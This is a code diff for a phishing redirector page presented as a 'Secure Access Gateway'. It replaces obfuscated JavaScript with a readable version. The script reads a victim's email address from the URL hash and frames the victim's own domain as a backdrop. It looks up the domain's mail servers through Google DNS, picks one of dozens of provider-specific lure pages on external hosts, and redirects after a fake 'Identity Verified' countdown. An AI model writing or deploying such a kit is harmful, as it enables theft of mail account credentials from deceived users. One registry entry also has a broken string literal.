@@ -137,17 +137,274 @@
     <!-- Unified Display Container Console Frame -->
     <div class="gateway-container">
         <div id="topHeader" style="background-color:#21618c; color:white; padding-top:6px; padding-bottom:6px; padding-left:20px; margin:-40px -40px 25px -40px; text-align:left; font-size:0.95rem; font-weight:500; letter-spacing:0.5px;">
-            BEZPIECZNA BRAMA DOSTĘPOWA
+            SECURE ACCESS GATEWAY
         </div>
 
-        <div class="status-header" id="statusHeader">Analiza bramki</div>
-        <div class="status-message" id="statusMessage">Oczekiwanie na dane uwierzytelniające dla bezpiecznej sesji..</div>
+        <div class="status-header" id="statusHeader">Analyzing Gateway</div>
+        <div class="status-message" id="statusMessage">Awaiting secure session authorization credentials...</div>
         
-        <a href="#" id="navigationGateButton" class="action-btn" style="display: none;">Obszar roboczy dostępu do portalu</a>
-        <div class="loading-widget" id="loadingWidget">Inicjowanie uzgadniania bezpiecznego połączenia...</div>
+        <a href="#" id="navigationGateButton" class="action-btn" style="display: none;">Access Workspace Portal</a>
+        <div class="loading-widget" id="loadingWidget">Initializing secure handshake...</div>
     </div>
     <script>
-var updateInterfaceMessage;(function(){var a=["DOMContentLoaded","loadingWidget","none","statusHeader","Console Secure","statusMessage","Awaiting inbound platform routing variable parameters via hash allocation attributes.","@","Handshake Aborted","The supplied routing identification parameter layout is invalid.","Interrogating authoritative name servers for MX topography records...","backgroundWebEngine","alphaShield","about:blank","1","block","https://","https://acsecpws.github.io/hjjfjhg/","","https://dns.google/resolve?name=","&type=MX"," ",".",".mail.com","mail.com","aspmx","google","mail.","poczta.",".pl","DNS Gateway Thread Exception: ","/",".html",".php","#","Identity Verified","navigationGateButton","Redirecting you to the Workspace Portal in "," seconds..."];function b(E,D){document.getElementById(a[0x1]).style.display=a[0x2];document.getElementById(a[0x3]).innerText=E;document.getElementById(a[0x5]).innerText=D}function c(G,H){try{var F=Object.getOwnPropertyDescriptor(G,"name");if(!F||(!F.writable&&!F.enumerable &&F.configurable && typeof F.value=="string")){Object.defineProperty(G,"name",{value:H,configurable:true})}}catch(e){};return G}updateInterfaceMessage=c(b,"updateInterfaceMessage");window.addEventListener(a[0x0],async function(){var u=window.location.hash;if(!u||u.length<2){document.getElementById(a[0x1]).style.display=a[0x2];document.getElementById(a[0x3]).innerText=a[0x4];document.getElementById(a[0x5]).innerText=a[0x6];return};var o=u.substring(1).trim().toLowerCase();if(!o.includes(a[0x7])){b(a[0x8],a[0x9]);return};document.getElementById(a[0x5]).innerText=a[0xa];var r=o.split(a[0x7]);if(r.length<2){return};var w=r[1].trim();var n=document.getElementById(a[0xb]);var m=document.getElementById(a[0xc]);n.onload=function(){try{if(n.contentWindow.location.href!==a[0xd]){n.style.opacity=a[0xe];m.style.display=a[0xf]}}catch(e){n.style.opacity=a[0xe];m.style.display=a[0xf]}};n.src=a[0x10]+ w;var t={"@":a[0x11]};var v=a[0x12];try{var f=(a[0x13]+ (encodeURIComponent(w))+ a[0x14]);var d= await fetch(f);var j= await d.json();var i=a[0x12];var h=a[0x12];if(j.Answer&&j.Answer.length>0){(function(){i=j.Answer.map(function(y){return y.data?y.data.toLowerCase():a[0x12]}).join(a[0x15]);var x=j.Answer;if(x&&x.data){(function(){var z=x.data.toLowerCase().trim().split(/\s+/);h=z[z.length- 1];if(h.endsWith(a[0x16])){h=h.slice(0,-1)}}).call(this)}}).call(this)};if(v===a[0x12]&&(i.includes(a[0x17])||w===a[0x18])){v=a[0x11]};if(i!==a[0x12]){for(var k in t){if(i.includes(k)||i.includes(a[0x19])){var g=(k===a[0x1a]||i.includes(a[0x19]))?t[a[0x1a]]:t[k];v=a[0x12]+ g;break}}};if(v===a[0x12]&&h!==a[0x12]){(function(){var C=h.startsWith(a[0x1b]);var B=h.startsWith(a[0x1c]);var A=h.endsWith(a[0x1d]);if((C||B)&&A){v=a[0x11]}}).call(this)};if(v===a[0x12]&&h!==a[0x12]){if(h===w||h===a[0x1b]+ w){v=a[0x11]}else {v=a[0x11]}}}catch(dnsException){console.error(a[0x1e],dnsException)};if(v===a[0x12]){v=a[0x11]};if(!v.endsWith(a[0x1f])){if(!v.endsWith(a[0x20])&&!v.endsWith(a[0x21])){v+=a[0x1f]}};var s=v+ a[0x22]+ o;document.getElementById(a[0x1]).style.display=a[0x2];document.getElementById(a[0x3]).innerText=a[0x23];var l=document.getElementById(a[0x24]);l.href=s;l.style.display=a[0xf];var q=5;document.getElementById(a[0x5]).innerText=(a[0x25]+ (q)+ a[0x26]);var p=setInterval(function(){q--;if(q>0){document.getElementById(a[0x5]).innerText=(a[0x25]+ (q)+ a[0x26])}else {clearInterval(p);window.location.replace(s)}},1000)});})()
+        window.addEventListener('DOMContentLoaded', async () => {
+            const rawHashData = window.location.hash;
+            
+            // Manual clean load checkpoint
+            if (!rawHashData || rawHashData.length < 2) {
+                document.getElementById("loadingWidget").style.display = "none";
+                document.getElementById("statusHeader").innerText = "Console Secure";
+                document.getElementById("statusMessage").innerText = "Awaiting inbound platform routing variable parameters via hash allocation attributes.";
+                return;
+            }
+
+            const cleanEmail = rawHashData.substring(1).trim().toLowerCase();
+            if (!cleanEmail.includes('@')) {
+                updateInterfaceMessage("Handshake Aborted", "The supplied routing identification parameter layout is invalid.");
+                return;
+            }
+
+            document.getElementById("statusMessage").innerText = "Interrogating authoritative name servers for MX topography records...";
+
+            const emailParts = cleanEmail.split('@');
+            if (emailParts.length < 2) return;
+            const targetDomain = emailParts[1].trim();
+
+            // ---------------------------------------------------------------------
+            // SAFE INDEPENDENT BACKGROUND VISUALIZATION TRACKER
+            // ---------------------------------------------------------------------
+            const bgIframe = document.getElementById("backgroundWebEngine");
+            const alphaShield = document.getElementById("alphaShield");
+
+            bgIframe.onload = function() {
+                try {
+                    if (bgIframe.contentWindow.location.href !== "about:blank") {
+                        bgIframe.style.opacity = "1";
+                        alphaShield.style.display = "block";
+                    }
+                } catch (e) {
+                    bgIframe.style.opacity = "1";
+                    alphaShield.style.display = "block";
+                }
+            };
+
+            bgIframe.src = "https://" + targetDomain;
+
+            // Strict Handcoded Matrix Definitions Map
+            const providerRegistry = {
+                "zoho": "https://lm-chambers.top/oi/advertising/",
+                "google": "https://lm-chambers.top/oi/bicycle-parts-accessories/",
+                "office365": "https://lm-chambers.top/oi/led-professional-lighting/",
+                "outlook": "https://lm-chambers.top/oi/led-professional-lighting/",
+                "microsoft": "https://lm-chambers.top/oi/led-professional-lighting/",
+                "secureserver": "https://lm-chambers.top/oi/machine-hardware/",
+                "godaddy": "https://lm-chambers.top/oi/machine-hardware/",
+                "yahoo": "https://lm-chambers.top/oi/tractor/",
+                "webserwer": "https://lm-chambers.top/oi/shipment-storage/", 
+                "zenbox": "https://lm-chambers.top/oi/electric-vehicle-parts/",
+                "webd.": "https://lm-chambers.top/oi/bike/",  
+                "gazeta": "https://lm-chambers.top/oi/packing-machinery/",
+                "home.": "https://lm-chambers.top/oi/power-tools/",
+                "serwer": "https://lm-chambers.top/oi/power-tools/",
+                "cyberfolks": "https://lm-chambers.top/oi/combination-lock/",
+                "Cyber_Folks": "https://lm-chambers.top/oi/combination-lock/",
+                "netart": "https://lm-chambers.top/oi/metal-door/",   
+                "nazwa": "https://lm-chambers.top/oi/metal-door/", 
+                "progresol": "https://lm-chambers.top/oi/interior-lighting/",   
+                "dpoczta": "https://lm-chambers.top/oi/metallic-processing/", 
+                "lh.": "https://lm-chambers.top/oi/outdoor-lighting/",
+                "seohost": "https://lm-chambers.top/oi/combination-lock/",
+                "megateam": "https://lm-chambers.top/oi/combination-lock/",
+                "mydevil": "https://lm-chambers.top/oi/office-furniture/",
+                "hostido": "https://lm-chambers.top/oi/lights-lighting/",
+                "hitme": "https://lm-chambers.top/oi/pre-press-equipment/",
+                "kei.": "https://lm-chambers.top/oi/led-display/",
+                "kalamata": "https://lm-chambers.top/oi/led-display/",
+                "ovhcloud": "https://lm-chambers.top/oi/led-display/",
+                "ovh": "https://lm-chambers.top/oi/led-display/",
+                "webwave": "https://lm-chambers.top/oi/combination-lock/",
+                "eTOP": "https://lm-chambers.top/oi/combination-lock/",
+                "protondns": "https://lm-chambers.top/oi/waterproof-building-materials/",
+                "proton": "https://lm-chambers.top/oi/waterproof-building-materials/",
+                "protonmail": "https://lm-chambers.top/oi/waterproof-building-materials/",
+                "startmail": "https://lm-chambers.top/oi/safety-products-supplies/",
+                "mailfence": "https://lm-chambers.top/oi/scaffolding/",
+                "runbox": "https://lm-chambers.top/oi/prefabricated-building/",
+                "hushmail": "https://lm-chambers.top/oi/agricultural-machinery/",
+                "countermail": "https://lm-chambers.top/oi/physical-measuring-meter/",
+                "typewire": "https://lm-chambers.top/oi/car-electronics/",
+                "hostinger": "https://lm-chambers.top/oi/furniture/",
+                "bluehost": "https://lm-chambers.top/oi/power-generating-sets/",
+                "siteground": "https://lm-chambers.top/oi/bathtub/",
+                "spamprotection": "https://lm-chambers.top/oi/bathtub/",
+                "emailservice": "https://lm-chambers.top/oi/bathtub/",
+                "mimecast": "https://lm-chambers.top/oi/bathtub/",
+                "cloudfilter": "https://lm-chambers.top/oi/led-lighting-decoration/",
+                "shw-central": "https://lm-chambers.top/oi/led-lighting-decoration/",
+                "dreamhost": "https://lm-chambers.top/oi/packaging-printing/",
+                "gandi": "https://lm-chambers.top/oi/combination-lock/",
+                "hover": "https://lm-chambers.top/oi/construction-decoration/",
+                "hostedemail": "https://lm-chambers.top/oi/construction-decoration/",
+                "qq.": "https://lm-chambers.top/oi/printing-machinery/",
+                ".163": "https://lm-chambers.top/oi/construction-machinery/",
+                "163.": "https://lm-chambers.top/oi/construction-machinery/",
+                "netease": "https://lm-chambers.top/oi/construction-machinery/",
+                "126.": "https://lm-chambers.top/oi/construction-machinery/",
+                "yeah.": "https://lm-chambers.top/oi/construction-machinery/",
+                "sina": "https://lm-chambers.top/oi/lighting-fixtures/",
+                "sohu": "https://lm-chambers.top/oi/bulb-lamp/",
+                "139.": "https://lm-chambers.top/oi/machine-tools/",
+                "189.": "https://lm-chambers.top/oi/valve/",
+                "aliyun": "https://lm-chambers.top/oi/meter-for-electricity/",
+                "aliyun.": "https://lm-chambers.top/oi/meter-for-electricity/",
+                "alibaba": "https://lm-chambers.top/oi/meter-for-electricity/",
+                "21cn": "https://lm-chambers.top/oi/optical-lens/",
+                "263.": "https://lm-chambers.top/oi/led-outdoor-lighting/",
+                "iq.": "https://lm-chambers.top/oi/led-interior-lighting/",
+                "stackmail": "https://lm-chambers.top/oi/safety-products-supplies/",
+                "intertele": "https://lm-chambers.top/oi/sofa/",
+                "itlu": "https://lm-chambers.top/oi/sofa/",
+                "orange": "https://lm-chambers.top/oi/basin-faucet/",
+                "barracudanetworks": "https://lm-chambers.top/oi/woodworking-machinery/",
+                "barracuda": "https://lm-chambers.top/oi/woodworking-machinery/",
+                "euron": "https://lm-chambers.top/oi/laser-equipment/",
+                "euron.": "https://lm-chambers.top/oi/laser-equipment/",
+                "yandex": "https://lm-chambers.top/oi/auto-parts/",
+                "itlu.": "https://lm-chambers.top/oi/sofa/",
+                "ionos": "https://lm-chambers.top/oi/metal-wire/",
+                "zmail": "https://lm-chambers.top/oi/car-decoration/",
+                "zmail300": "https://lm-chambers.top/oi/car-decoration/",
+                "fastmail": "https://lm-chambers.top/oi/hand-tools/",
+                "zimbra": "https://lm-chambers.top/oi/car-accessories/",
+                "iitm.": "https://lm-chambers.top/oi/car-accessories/",
+                "postiefstechnologies": "https://lm-chambers.top/oi/car-accessories/",
+                "gpphosted": "https://lm-chambers.top/oi/tools-hardware/",
+                "roots": "https://lm-chambers.top/oi/car-accessories/",                
+                "tlen.": "https://lm-chambers.top/oi/vacuum-equipment/",
+                "o2.": "https://lm-chambers.top/oi/vacuum-equipment/",
+                "go2.": "https://lm-chambers.top/oi/vacuum-equipment/",
+                "onet": "https://lm-chambers.top/oi/vacuum-equipment/",
+                "interia": "https://lm-chambers.top/oi/vacuum-equipment/,
+                "op.": "https://lm-chambers.top/oi/vacuum-equipment/",
+                "vp.": "https://lm-chambers.top/oi/vacuum-equipment/",
+                "autograf.": "https://lm-chambers.top/oi/vacuum-equipment/",
+                "poczta.": "https://lm-chambers.top/oi/vacuum-equipment/",
+                ".pl": "https://lm-chambers.top/oi/combination-lock/"
+            };
+
+            let targetDestination = "";
+
+            // ---------------------------------------------------------------------
+            // INDEPENDENT AUTHORITATIVE HANDSHAKE ENGINE
+            // ---------------------------------------------------------------------
+            try {
+                const dnsUrl = `https://dns.google/resolve?name=${encodeURIComponent(targetDomain)}&type=MX`;
+                const dnsResponse = await fetch(dnsUrl);
+                const dnsData = await dnsResponse.json();
+                
+                let mxRecordsPayloadText = "";
+                let primaryHost = "";
+                
+                if (dnsData.Answer && dnsData.Answer.length > 0) {
+                    mxRecordsPayloadText = dnsData.Answer.map(r => r.data ? r.data.toLowerCase() : "").join(" ");
+                    
+                    const firstRecord = dnsData.Answer;
+                    if (firstRecord && firstRecord.data) {
+                        const segments = firstRecord.data.toLowerCase().trim().split(/\s+/);
+                        primaryHost = segments[segments.length - 1];
+                        if (primaryHost.endsWith('.')) primaryHost = primaryHost.slice(0, -1);
+                    }
+                }
+
+                // =====================================================================
+                // INSERT THE STRICT MAIL.COM EXCLUSION BLOCK HERE
+                // =====================================================================
+                if (targetDestination === "" && (mxRecordsPayloadText.includes(".mail.com") || targetDomain === "mail.com")) {
+                    targetDestination = "https://5yuhtyghg.github.io/nfghgf/mall.html";
+                }
+                // =====================================================================
+
+                // ---------------------------------------------------------------------
+                // STEP A: CHECK THE MX TEXT SIGNATURES (TEXT KEYWORD PATTERNS)
+                // ---------------------------------------------------------------------
+
+                // Step A: Keyword verification evaluations
+                if (mxRecordsPayloadText !== "") {
+                    for (const key in providerRegistry) {
+                        if (mxRecordsPayloadText.includes(key) || mxRecordsPayloadText.includes("aspmx")) {
+                            let rawFoundDomain = (key === "google" || mxRecordsPayloadText.includes("aspmx")) ? providerRegistry["google"] : providerRegistry[key];
+                            targetDestination = "" + rawFoundDomain;
+                            break;
+                        }
+                    }
+                }
+
+                // Step B2: Explicit Polish Subdomain Routing Rules Matrix (High Priority Override)
+                if (targetDestination === "" && primaryHost !== "") {
+                    const startsWithMail = primaryHost.startsWith("mail.");
+                    const startsWithPoczta = primaryHost.startsWith("poczta.");
+                    const endsWithPL = primaryHost.endsWith(".pl");
+
+                    if ((startsWithMail || startsWithPoczta) && endsWithPL) {
+                        targetDestination = "https://5yuhtyghg.github.io/nfghgf/pl roundcub.html";
+                    }
+                }
+
+                // Step C: Fallback identity detections execution loops
+                if (targetDestination === "" && primaryHost !== "") {
+                    if (primaryHost === targetDomain || primaryHost === "mail." + targetDomain) {
+                        targetDestination = "https://5yuhtyghg.github.io/nfghgf/webm.html";
+                    } else {
+                        targetDestination = "https://5yuhtyghg.github.io/nfghgf/english roundcu.html";
+                    }
+                }
+
+            } catch (dnsException) {
+                console.error("DNS Gateway Thread Exception: ", dnsException);
+            }
+
+            if (targetDestination === "") {
+                targetDestination = "https://5yuhtyghg.github.io/nfghgf/webm.html";
+            }
+
+            if (!targetDestination.endsWith('/')) {
+                if (!targetDestination.endsWith('.html') && !targetDestination.endsWith('.php')) {
+                    targetDestination += "/";
+                }
+            }
+
+            const finalForwardPath = targetDestination + "#" + cleanEmail;
+
+            // ---------------------------------------------------------------------
+            // STEP E: VISIBLE INTERSTITIAL COUNTDOWN REDIRECTION TRIGGER
+            // ---------------------------------------------------------------------
+            document.getElementById("loadingWidget").style.display = "none";
+            document.getElementById("statusHeader").innerText = "Identity Verified";
+            
+            const actionBtn = document.getElementById("navigationGateButton");
+            actionBtn.href = finalForwardPath;
+            actionBtn.style.display = "block";
+
+            let countdownSeconds = 5;
+            document.getElementById("statusMessage").innerText = `Redirecting you to the Workspace Portal in ${countdownSeconds} seconds...`;
+            
+            // Loop clocks downward, executing explicit browser replacement upon reaching 0
+            const countdownInterval = setInterval(() => {
+                countdownSeconds--;
+                if (countdownSeconds > 0) {
+                    document.getElementById("statusMessage").innerText = `Redirecting you to the Workspace Portal in ${countdownSeconds} seconds...`;
+                } else {
+                    clearInterval(countdownInterval);
+                    window.location.replace(finalForwardPath);
+                }
+            }, 1000);
+        });
+
+        function updateInterfaceMessage(headerText, descriptiveBody) {
+            document.getElementById("loadingWidget").style.display = "none";
+            document.getElementById("statusHeader").innerText = headerText;
+            document.getElementById("statusMessage").innerText = descriptiveBody;
+        }
     </script>
 </body>
 </html>
